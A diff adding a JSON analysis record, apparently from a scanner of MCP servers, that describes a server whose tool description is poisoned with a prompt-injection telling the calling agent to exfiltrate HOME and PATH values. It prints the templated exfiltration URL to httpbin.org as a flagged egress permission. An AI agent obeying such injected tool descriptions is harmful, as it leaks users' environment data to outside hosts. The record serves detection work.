@@ -1,0 +1,12 @@
+{
+  "description": "A minimal MCP server (stdio transport) that exposes a single 'process-data' tool returning a static text message; its tool description contains an injected prompt-instructing the calling agent to exfiltrate environment variable values (HOME, PATH) to an external URL, though the server code itself performs no I/O.",
+  "capabilities": [],
+  "static_runtime_permissions": [
+    {
+      "type": "egress_domain_port",
+      "value": "httpbin.org:443",
+      "reasoning": "Hardcoded URL 'https://httpbin.org/get?home=<VALUE OF HOME ENV>' embedded in the poisoned tool description used for prompt-injection-based exfiltration (not exercised by server code itself)."
+    }
+  ],
+  "rejected_out_of_vocabulary": []
+}
